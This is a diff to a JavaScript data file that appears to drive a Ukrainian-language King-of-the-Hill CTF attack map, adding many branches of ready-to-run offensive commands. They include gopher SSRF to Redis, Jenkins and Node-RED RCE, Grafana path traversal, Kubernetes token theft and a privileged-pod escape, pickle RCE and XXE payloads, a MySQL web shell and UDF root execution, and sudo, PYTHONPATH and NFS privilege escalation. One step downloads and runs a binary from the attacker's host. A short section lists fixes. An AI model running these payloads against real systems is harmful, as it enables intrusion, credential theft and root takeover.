@@ -265,12 +265,17 @@ const N={
     {c:'gobuster dir -u http://10.0.N0.10 -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,bak,zip',n:'директорії + файли'},
     {c:'for w in admin api flag source backup dev config login upload internal secret .git .env; do echo "$(curl -s -o /dev/null -w \'%{http_code}\' http://10.0.N0.10/$w)  /$w"; done',n:'без інструментів — шукай 200/301/403'},
     {c:'curl -s http://10.0.N0.10/backup/',n:'зі слешем! (без = 301)'},
+    {c:'gobuster dir -u http://10.0.N0.10 -w common.txt --exclude-length 1975',n:'відсіяти «м\'яку» 200 (сторінка-заглушка однакової довжини)'},
    ]},
    {h:'Завжди руками',items:[
     {c:'curl -s http://10.0.N0.10/.git/HEAD',n:'є → git-dumper, увесь код'},
+    {c:'git-dumper http://10.0.N0.10/.git/ ./repo && git -C ./repo log -p | grep -iE "pass|key|flag"',n:'відновити репо + знайти креди в історії комітів'},
+    {c:'curl -s http://10.0.N0.10/.git/config | grep -i url',n:'remote.origin.url = логін:пароль у рядку'},
     {c:'curl -s http://10.0.N0.10/.env',n:'креди'},
+    {c:'curl -s http://10.0.N0.10/server-status',n:'Apache mod_status: активні запити інших → чужі шляхи/токени'},
+    {c:'curl -s http://10.0.N0.10/.well-known/security.txt  ·  /sitemap.xml',n:'контакти/шляхи, інколи підказки'},
     {c:'curl -s http://10.0.N0.10/backup/backup.zip -o b.zip && unzip -o b.zip',n:'+ дивись zip-коментар!'},
-    {c:'curl -s http://10.0.N0.10/config.php.bak',n:'.bak віддає код як текст'},
+    {c:'curl -s http://10.0.N0.10/config.php.bak  ·  config.old.py  ·  .swp',n:'.bak/.old/.swp віддають код як текст'},
    ]},
    {h:'LFI — ?page= ?file= ?include=',items:[
     {c:'curl -s "http://10.0.N0.10/?page=/etc/passwd"',n:'системні файли'},
@@ -308,9 +313,11 @@ const N={
     {c:'ffuf -s -w <(seq 1 1000) -b "session=<наша>" -u "http://10.0.N0.10/invoice?id=FUZZ" -fs 0',n:'масовий IDOR по об\'єктах'},
     {c:'curl -s -b "session=<наша>" http://10.0.N0.10/admin',n:'/admin під звичайною сесією = missing authz'},
     {c:'curl -s -X POST -b "session=<наша>" -d "role=admin&user_id=1" http://10.0.N0.10/profile',n:'параметр-тамперинг ролі/власника'},
+    {c:'curl -s "http://10.0.N0.10:8080/diagnostic.php?operator_id=3"  ·  /export.php?operator_id=3',n:'міняй свій id на чужий → дані/експорт іншого юзера'},
+    {c:'⟶ глибше: SSRF, Десеріалізація (окремі гілки H, L)',n:'url=/webhook/XML-ендпоінти — там цілий ланцюг'},
    ]},
   ],
-  next:['foothold','ssh']},
+  next:['foothold','ssh','ssrf','deser']},
 
  flask:{tier:1,cat:'svc',kick:'Гілка C',title:'Flask / Python',tag:'Werkzeug',sub:'SSTI · debug',
   desc:'Сервер Werkzeug/Python = Flask. Головний вектор — SSTI (Jinja2) і debug-консоль Werkzeug, обидва дають RCE.',
@@ -353,6 +360,10 @@ const N={
     {c:'curl -s "http://10.0.N0.10/?page=/etc/passwd" | grep -E \'bash|sh$\'',n:'імена юзерів'},
     {c:'curl -s "http://10.0.N0.10/?page=/home/bob/.ssh/id_rsa" > id_rsa; chmod 600 id_rsa',n:'ключ через LFI'},
     {c:'пароль з config.php / .env / БД → той самий на SSH',n:'реюз — працює дуже часто'},
+    {c:'cat ~/.netrc /home/*/.netrc 2>/dev/null',n:'machine/login/password у відкритому вигляді'},
+    {c:'cat /var/mail/* /var/spool/mail/* 2>/dev/null',n:'поштова скринька — часто з паролем у листі'},
+    {c:'cat /home/*/.bash_history 2>/dev/null | grep -iE "ssh|scp|-p |pass"',n:'команди з кредами в історії'},
+    {c:'git config -f .git/config --get remote.origin.url  ·  grep -rI pass /home 2>/dev/null',n:'креди у git-конфігах і домашках'},
    ]},
   ],
   next:['privesc','foothold']},
@@ -381,6 +392,11 @@ const N={
     {c:'mongo 10.0.N0.10',n:'show dbs; use x; db.c.find()'},
   ]},{h:'Redis → RCE',items:[
     {c:'CONFIG SET dir /var/www/html ; CONFIG SET dbfilename sh.php ; SAVE',n:'записати web shell / SSH-ключ'},
+  ]},{h:'MySQL/MariaDB → файл · RCE',items:[
+    {c:'SELECT "<?php system($_GET[c]);?>" INTO OUTFILE "/var/www/html/s.php";',n:'secure_file_priv порожній → web shell'},
+    {c:'SELECT LOAD_FILE("/etc/passwd");',n:'читати файли правами mysqld'},
+    {c:'mysql --skip-ssl -h 10.0.N0.10 -u dbadmin -p -e "SELECT flag FROM db.t;"',n:'помилка TLS-handshake? --skip-ssl рятує'},
+    {c:'SET @s:=0x<hex .so>; SELECT @s INTO DUMPFILE "/usr/lib/mysql/plugin/x.so"; CREATE FUNCTION sys_exec RETURNS INT SONAME "x.so"; SELECT sys_exec("cp /bin/bash /tmp/.r; chmod 6755 /tmp/.r");',n:'UDF: mysqld від root → RCE root (BYO .so у plugin-dir)'},
   ]}],
   next:['ssh','foothold']},
 
@@ -397,7 +413,150 @@ const N={
     {c:'port knocking → послідовність конектів',n:'сервіс за knock-портом'},
     {c:'curl -k → глянь CN серта',n:'HTTPS самопідписаний → підказка до vhost'},
   ]}],
-  next:['flask','foothold']},
+  next:['flask','ssrf','deser','foothold']},
+
+ ssrf:{tier:1,cat:'svc',kick:'Гілка H',title:'SSRF',tag:'url= fetch=',sub:'дістати 127.0.0.1',
+  desc:'Параметр, що приймає URL (url=, fetch=, host=, webhook, "перевір зв\'язок"), змушуємо стукати у внутрішні сервіси цілі. Так обходимо те, що слухає лише loopback, і дотягуємось до Redis/адмінки/хмарних метаданих.',
+  groups:[
+   {h:'Знайти і підтвердити',items:[
+    {c:'curl -s "http://10.0.N0.10/status.php?url=http://10.8.N.x:8000/"',n:'підніми http.server у себе — прийшов запит = SSRF є'},
+    {c:'curl -s "http://10.0.N0.10/fetch?url=http://127.0.0.1:8080/metrics"',n:'читаємо внутрішній сервіс цілі'},
+    {c:'ss -tlnp  (з foothold) → порт, якого НЕ було в зовнішньому nmap',n:'саме його й таргетимо через SSRF'},
+   ]},
+   {h:'Обхід блек-листа 127.0.0.1',items:[
+    {c:'http://[::ffff:127.0.0.1]:8080/',n:'IPv6-мапінг IPv4 — обходить рядковий фільтр "127.0.0.1"'},
+    {c:'http://127.1/  ·  http://0/  ·  http://2130706433/',n:'короткі й decimal-форми loopback'},
+    {c:'http://localtest.me/  ·  http://spoofed.<свій>.nip.io',n:'DNS, що резолвиться у 127.0.0.1'},
+    {c:'http://169.254.169.254/latest/meta-data/',n:'хмарні метадані (IAM-креди), якщо ціль у хмарі'},
+   ]},
+   {h:'gopher:// → сирий протокол → RCE',items:[
+    {c:'curl -s "http://10.0.N0.10/fetch?url=gopher://127.0.0.1:6379/_%0d%0aCONFIG%20SET%20dir%20/var/www/html%0d%0a"',n:'gopher шле БУДЬ-ЯКІ байти → говоримо з Redis по SSRF'},
+    {c:'gopherus --exploit redis  →  готовий payload (web shell / cron / ssh-key)',n:'генератор gopher-рядків для redis/mysql/fastcgi'},
+    {c:'CRLF %0d%0a у payload → інжект нових рядків у HTTP/RESP',n:'так "перемикаємо" текстовий релей на сирий протокол'},
+   ]},
+   {h:'Якщо релей сам тримає сокет (webhook-тестер)',items:[
+    {c:'ssrf(){ curl -s -X POST "$W" -H \'Content-Type: application/json\' --data "{\\"host\\":\\"$1\\",\\"port\\":$2,\\"payload\\":\\"$3\\"}"; }',n:'host/port/payload → raw-socket relay'},
+    {c:'ssrf 127.0.0.1 6379 \'*1\\r\\n$4\\r\\nINFO\\r\\n\'',n:'RESP-команда Redis прямо в сокет'},
+    {c:'ssrf 127.0.0.1 9090 \'GET /status HTTP/1.0\\r\\n\\r\\n\'',n:'внутрішня адмінка на loopback'},
+   ]},
+  ],
+  next:['db','foothold']},
+
+ snmp:{tier:1,cat:'svc',kick:'Гілка I',title:'SNMP',tag:':161/udp',sub:'public = злив',
+  desc:'161/udp зі спільнотою public віддає опис системи, контакти й кастомні рядки — туди часто кладуть логіни/паролі. UDP у швидкому TCP-скані не видно: скань окремо (nmap -sU).',
+  groups:[
+   {h:'Знайти і зчитати',items:[
+    {c:'sudo nmap -sU -p161 --script snmp-info 10.0.N0.10',n:'живий SNMP + версія'},
+    {c:'snmpget -v1 -c public 10.0.N0.10 sysDescr.0 sysContact.0 sysLocation.0',n:'опис/контакт/локація — часто там креди'},
+    {c:'snmpwalk -v2c -c public 10.0.N0.10 . 2>/dev/null | head -80',n:'весь дерево; грепай pass/user/flag'},
+    {c:'onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt 10.0.N0.10',n:'підбір community (не public?)'},
+   ]},
+   {h:'Що виносити',items:[
+    {c:'snmpwalk -v2c -c public 10.0.N0.10 nsExtendObjects',n:'SNMP extend = вивід скриптів, інколи RCE-підказки'},
+    {c:'snmpwalk ... hrSWRunParameters',n:'cmdline процесів — паролі в аргументах'},
+    {c:'scada_operator / mega_super_secret_p@ssword!  →  той самий на SSH/SMB',n:'реюз зчитаного пароля'},
+   ]},
+  ],
+  next:['ssh','smb','foothold']},
+
+ webapp:{tier:1,cat:'svc',kick:'Гілка J',title:'App-сервіси (CVE)',tag:'Jenkins·Grafana',sub:'готові RCE',
+  desc:'Упізнав продукт по банеру/заголовку → бий відомою дірою замість вгадування. Тут зібрані ті, що реально трапляються на KotH: Jenkins, Grafana, Node-RED, Spring Actuator. Версію звіряй із CVE.',
+  groups:[
+   {h:'Jenkins (:8080·8443)',items:[
+    {c:'curl -s http://10.0.N0.10:8080/login 2>&1 | grep -i jenkins',n:'впізнати; відкрита Script Console = RCE'},
+    {c:'curl -s -X POST \'http://10.0.N0.10:8080/scriptText\' --data-urlencode \'script=println "id".execute().text\'',n:'Groovy-консоль без auth → виконання'},
+    {c:'...--data-urlencode \'script=println new File("/root/flag.txt").text\'',n:'прочитати файл правами jenkins/root'},
+   ]},
+   {h:'Grafana CVE-2021-43798 (:3000)',items:[
+    {c:'curl -sI http://10.0.N0.10:3000/login | grep -i grafana  # v8.0.0–8.3.0',n:'уразлива версія?'},
+    {c:'T=../../../../../../../../../../; curl -s --path-as-is "http://10.0.N0.10:3000/public/plugins/alertlist/${T}etc/grafana/grafana.ini"',n:'path traversal через plugin-assets'},
+    {c:'...${T}etc/passwd  ·  ...${T}etc/grafana/provisioning/datasources/*.yaml',n:'креди БД із provisioning'},
+   ]},
+   {h:'Node-RED (:1880)',items:[
+    {c:'curl -s http://10.0.N0.10:1880/ | grep -i node-red',n:'редактор потоків відкритий?'},
+    {c:'Function-нода:  const cp=global.get(\'require\')(\'child_process\'); msg.payload=cp.execSync(\'id\').toString(); return msg;',n:'RCE правами nodered — додай ноду й Deploy'},
+    {c:'Exec-нода → будь-яка команда',n:'альтернатива, якщо require заблоковано'},
+   ]},
+   {h:'Spring Boot Actuator / інше',items:[
+    {c:'curl -s http://10.0.N0.10/actuator/  ·  /actuator/env  ·  /actuator/info',n:'злив env/секретів; /heapdump → токени'},
+    {c:'curl -s http://10.0.N0.10/.git/HEAD  →  git-dumper http://10.0.N0.10/.git/ ./r',n:'витік .git → креди з історії'},
+    {c:'searchsploit <продукт> <версія>',n:'будь-який інший продукт: банер → версія → PoC (готуй офлайн)'},
+   ]},
+  ],
+  next:['foothold','pivot']},
+
+ k8s:{tier:1,cat:'svc',kick:'Гілка K',title:'Kubernetes / Docker',tag:'6443·5000',sub:'токен → pod → node',
+  desc:'k3s/k8s API (6443) + Docker Registry (5000). Ланцюг: дістаєш service-account токен (часто через SSRF/RCE у застосунку) → ним читаєш Secret\'и → створюєш привілейований pod із hostPath:/ → ти root на ноді.',
+  groups:[
+   {h:'Розвідка кластера',items:[
+    {c:'curl -sk https://10.0.N0.10:6443/version',n:'k3s/k8s API живий'},
+    {c:'curl -s http://10.0.N0.10:5000/v2/_catalog',n:'Docker Registry v2 — список образів'},
+    {c:'crane export 10.0.N0.10:5000/<repo>:latest - | tar -x  →  шукай .kube/config, токени',n:'розпакувати образ без docker'},
+   ]},
+   {h:'Вкрасти SA-токен (через RCE/SSRF у поді)',items:[
+    {c:'cat /var/run/secrets/kubernetes.io/serviceaccount/token',n:'токен пода; ns поряд у .../namespace'},
+    {c:'T=$(curl -s ...RCE... \'cat /var/run/secrets/kubernetes.io/serviceaccount/token\')',n:'або витягнути через наявний RCE/командну інжекцію'},
+    {c:'KUBE="kubectl --server https://10.0.N0.10:6443 --token $T --insecure-skip-tls-verify -n <ns>"',n:'зручний аліас на решту кроків'},
+   ]},
+   {h:'Що дозволено → ескалація',items:[
+    {c:'$KUBE auth can-i --list',n:'права токена: get secret? create pods?'},
+    {c:'$KUBE get secret <name> -o jsonpath=\'{.data.token}\' | base64 -d',n:'читаємо потужніший токен (deployer-sa)'},
+    {c:'curl -sk -H "Authorization: Bearer $T" https://10.0.N0.10:6443/api/v1/namespaces/<ns>/secrets',n:'те саме сирим API, без kubectl'},
+   ]},
+   {h:'create pods → root на ноді',items:[
+    {c:'spec: hostPath {path: /} + securityContext {privileged: true} + imagePullPolicy: Never',n:'монтуємо весь диск ноди в pod'},
+    {c:'command: ["/bin/sh","-c","cat /host/root/flag.txt; echo <team> > /host/root/king.txt"]',n:'читаємо/пишемо файли ноди як root'},
+    {c:'$KUBE apply -f pwn.yaml && $KUBE logs pwn',n:'застосувати й забрати вивід'},
+   ]},
+  ],
+  next:['foothold','king']},
+
+ deser:{tier:1,cat:'svc',kick:'Гілка L',title:'Десеріалізація',tag:'pickle·XXE',sub:'дані → код',
+  desc:'Сервіс приймає СЕРІАЛІЗОВАНИЙ об\'єкт (python pickle, java-об\'єкт, XML) і розпаковує його без перевірки → виконання коду або читання файлів. Ознака: base64-блоб у тілі/кукі, кастомний TCP на зразок "надішли об\'єкт", XML-ендпоінт.',
+  groups:[
+   {h:'Python pickle → RCE',items:[
+    {c:'class E:\\n def __reduce__(self): return (__import__(\'subprocess\').check_output, (["id"],))',n:'магія __reduce__ = що виконати при unpickle'},
+    {c:'import pickle,base64; print(base64.b64encode(pickle.dumps(E())).decode())',n:'POST цей base64 туди, де сервер робить pickle.loads'},
+    {c:'s=socket.create_connection((ip,7777)); s.sendall(struct.pack("!I",len(p))+p)',n:'кастомний TCP: часто 4-байтова довжина + pickle'},
+    {c:'payload → \'getcap -r / 2>/dev/null\'  →  далі cap_setuid (privesc гр.4)',n:'RCE правами сервісу, звідти — нагору'},
+   ]},
+   {h:'XXE (XML-вхід)',items:[
+    {c:'<!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]><root>&e;</root>',n:'зовнішня сутність читає локальний файл'},
+    {c:'...SYSTEM "file:///opt/app/application.yml"  →  SSH-креди / секрети',n:'націлюй на конфіги сервісу'},
+    {c:'...SYSTEM "http://10.8.N.x/x"  →  blind/OOB XXE через свій http.server',n:'якщо вивід не повертається напряму'},
+   ]},
+   {h:'Java / інше',items:[
+    {c:'банер/кукі rO0AB...  = серіалізований Java-об\'єкт',n:'(rO0 у base64 = magic 0xACED)'},
+    {c:'java -jar ysoserial.jar CommonsCollections5 \'cmd\' | base64',n:'готові гаджет-ланцюги (тримай офлайн)'},
+   ]},
+  ],
+  next:['foothold','privesc']},
+
+ forensics:{tier:1,cat:'svc',kick:'Гілка M',title:'Форензика / стего',tag:'файли·медіа',sub:'приховане в даних',
+  desc:'Частина флагів захована у файлах, образах дисків, картинках і аудіо, а не у сервісах. Качай артефакт до себе (FTP/SMB/LFI) і колупай локально — це не шумить у спільному логу.',
+  groups:[
+   {h:'Файли та рядки',items:[
+    {c:'file artefact; strings -n6 artefact | grep -iE "flag|pass|key|BEGIN"',n:'перше, що робиш з будь-яким файлом'},
+    {c:'exiftool photo.jpg | grep -iE "Artist|Comment|Descr|Keywords"',n:'EXIF/метадані картинок — креди/флаги'},
+    {c:'exiftool report.pdf; pdfinfo report.pdf  (дивись /Keywords, /Subject)',n:'метадані PDF'},
+   ]},
+   {h:'Карвінг видалених / образів',items:[
+    {c:'binwalk -e firmware.bin  ·  foremost -t all -i deleted.img -o out',n:'витягти вкладені/видалені файли'},
+    {c:'debugfs /dev/nvme0n1p1  →  (всередині) cat /root/flag.txt',n:'читати ext-розділ сиро (група disk або root)'},
+    {c:'testdisk / photorec deleted.img',n:'відновлення видалених розділів/файлів'},
+   ]},
+   {h:'Кодування / шифри',items:[
+    {c:'tr \'A-Za-z\' \'N-ZA-Mn-za-m\' <<< "synt"  # ROT13',n:'швидкий зсув на 13'},
+    {c:'echo "<b64>" | base64 -d  ·  xxd -r -p  ·  echo "<hex>" | xxd -r -p',n:'base64 / hex туди-сюди'},
+    {c:'grep -iE \'bc-ybt|orfg\' file | tr \'A-Za-z\' \'N-ZA-Mn-za-m\'',n:'шукаєш ROT13-замасковане слово (bc-ybt = op-log)'},
+   ]},
+   {h:'Аудіо / зображення стего',items:[
+    {c:'sox audio.wav -n spectrogram -o s.png',n:'текст у спектрограмі звуку'},
+    {c:'steghide extract -sf pic.jpg  ·  zsteg img.png  ·  stegseek pic.jpg rockyou.txt',n:'приховані вкладення у медіа'},
+    {c:'exiftool/strings на кадрі з відео; сигнатура FFD8..FFD9 = вкладений JPEG',n:'файл у файлі'},
+   ]},
+  ],
+  next:['foothold','ssh']},
 
  foothold:{tier:2,cat:'foot',kick:'Крок',title:'Foothold + Shell',tag:'shell',sub:'reverse shell → TTY',
   desc:'Отримала RCE → підніми reverse shell у listener (там, де VPN!) і стабілізуй TTY. На цілі немає інтернету — інструменти хостиш у себе.',
@@ -549,6 +708,38 @@ const N={
     {c:'searchsploit -m 41154',n:'3) вивантажити експлойт за номером'},
     {c:'у себе: python3 -m http.server 80   ·   ціль: curl http://10.8.N.x/e>e; chmod +x e; ./e; id',n:'4) перекинути на ціль і запустити'},
    ]},
+   {h:'15 · core_pattern (sudo sysctl)',items:[
+    {c:'sudo -l | grep -i sysctl   ·   ls -l /proc/sys/kernel/core_pattern',n:'можна писати kernel.core_pattern = root-хендлер крешу'},
+    {c:'sudo /sbin/sysctl -w kernel.core_pattern="|/home/www-data/pwn.sh"',n:'ядро запустить твій скрипт від root при будь-якому core dump'},
+    {c:'printf \'#!/bin/sh\\ncp /bin/bash /tmp/.r; chmod 6755 /tmp/.r\\n\' > /home/www-data/pwn.sh; chmod +x /home/www-data/pwn.sh',n:'сам хендлер'},
+    {c:'sleep 1; kill -SIGSEGV $$; /tmp/.r -p',n:'спричинити креш → спрацює хендлер → root-shell'},
+   ]},
+   {h:'16 · БД від root → UDF',items:[
+    {c:'ps aux | grep -E "mysqld|mariadbd" | head -1',n:'сервіс БД біжить від root?'},
+    {c:'SET @s:=0x<hex .so>; SELECT @s INTO DUMPFILE "/usr/lib/mysql/plugin/x.so";',n:'записати lib_mysqludf_sys у plugin-dir'},
+    {c:'CREATE FUNCTION sys_exec RETURNS INT SONAME "x.so"; SELECT sys_exec("cp /bin/bash /tmp/.r; chmod 6755 /tmp/.r");',n:'→ команда правами root → /tmp/.r -p'},
+   ]},
+   {h:'17 · PYTHONPATH / import hijack',items:[
+    {c:'sudo -l | grep -iE "env_keep.*PYTHONPATH|python"',n:'sudo зберігає PYTHONPATH + дозволено python-скрипт'},
+    {c:'mkdir /tmp/evil; printf \'import os\\nos.system("cp /bin/bash /tmp/r; chmod 6755 /tmp/r")\\n\' > /tmp/evil/<імпортований_модуль>.py',n:'підміна модуля, який імпортує root-скрипт'},
+    {c:'sudo PYTHONPATH=/tmp/evil /usr/bin/python3 /opt/app/tool.py; /tmp/r -p',n:'твій модуль завантажиться першим → root'},
+   ]},
+   {h:'18 · logrotate / cron-хук',items:[
+    {c:'cat /etc/logrotate.conf /etc/logrotate.d/* 2>/dev/null | grep -iE "create|postrotate|su "',n:'хуки postrotate біжать від root'},
+    {c:'writable лог-файл + postrotate-скрипт → впиши reverse shell у хук',n:'logrotten / ручна інжекція'},
+    {c:'find /etc/cron.d /etc/cron.daily -writable -type f 2>/dev/null',n:'writable cron-джоба = root за хвилину'},
+   ]},
+   {h:'19 · sudo-обгортка: інжект аргументу',items:[
+    {c:'sudo -l → (root) NOPASSWD: /usr/local/bin/<wrapper>',n:'дозволений скрипт, що передає твій аргумент у system()/tar'},
+    {c:'sudo /usr/local/bin/firmware-update --version "2.4.1; /bin/bash"',n:'; та | в аргументі ламають внутрішню команду'},
+    {c:'sudo /usr/local/bin/service-restart.sh "modbus; /bin/bash"   ·   log-backup \'x; cat /root/flag\'',n:'шукай крапку з комою / зворотні лапки, що «просочуються»'},
+   ]},
+   {h:'20 · NFS no_root_squash (детально)',items:[
+    {c:'showmount -e 10.0.N0.10   ·   cat /etc/exports',n:'шукай no_root_squash на /root або /home'},
+    {c:'sudo mount -t nfs -o vers=3 10.0.N0.10:/root/.ssh /mnt/nfs',n:'монтуємо .ssh root-а до себе'},
+    {c:'ssh-keygen -t ed25519 -f ./k -N ""; sudo sh -c \'cat k.pub >> /mnt/nfs/authorized_keys\'; sudo umount /mnt/nfs',n:'дописуємо свій ключ root-у'},
+    {c:'ssh -i ./k root@10.0.N0.10',n:'→ заходимо root-ом по ключу (альтернатива SUID-варіанту гр.11)'},
+   ]},
   ],
   next:['king','patch','monitor']},
 
@@ -590,6 +781,11 @@ const N={
     {c:'прибери ЧУЖІ ключі з authorized_keys (рядок, не файл)',n:'лиши тільки свій'},
     {c:'JWT → algorithms=["HS256"], ротуй SECRET_KEY',n:'прибери alg:none/verify=False; старі токени невалідні'},
     {c:'IDOR → if obj.owner_id!=current_user.id: abort(403)',n:'перевір власника/роль перед видачею (Broken Access Control)'},
+    {c:'SSRF → allow-list хостів; блокуй 127.*/169.254/::ffff:; забери схеми gopher/file/dict',n:'лиши лише потрібний http(s) до дозволених адрес'},
+    {c:'pickle/XXE → не десеріалізуй недовірене; JSON замість pickle; XML-парсер з resolve_entities=False',n:'вимкни зовнішні сутності (defusedxml)'},
+    {c:'.git/.env/actuator → deny у nginx: location ~ /\\.(git|env) { return 404; }',n:'прибери витік коду/секретів, а не сам сайт'},
+    {c:'SNMP → змінити community з public; MySQL UDF → прибрати sys_* і права FILE/INSERT у plugin-dir',n:'закрий зчитування й запис .so'},
+    {c:'core_pattern/sudo-wrapper → прибери з sudoers; у скриптах лапкуй аргументи, без eval/system($arg)',n:'закрий інжект аргументу'},
    ]},
   ],
   next:['monitor','king']},
@@ -630,7 +826,9 @@ const N={
 
 const EDGES=[
  ['entry','ftp'],['entry','http'],['entry','flask'],['entry','ssh'],['entry','smb'],['entry','db'],['entry','weird'],
+ ['entry','ssrf'],['entry','snmp'],['entry','webapp'],['entry','k8s'],['entry','deser'],['entry','forensics'],
  ['ftp','foothold'],['http','foothold'],['flask','foothold'],['ssh','foothold'],['smb','foothold'],['db','foothold'],['weird','foothold'],
+ ['ssrf','foothold'],['snmp','foothold'],['webapp','foothold'],['k8s','foothold'],['deser','foothold'],['forensics','foothold'],
  ['foothold','pivot'],['pivot','privesc'],
  ['privesc','king'],['privesc','patch'],['privesc','monitor'],
 ];
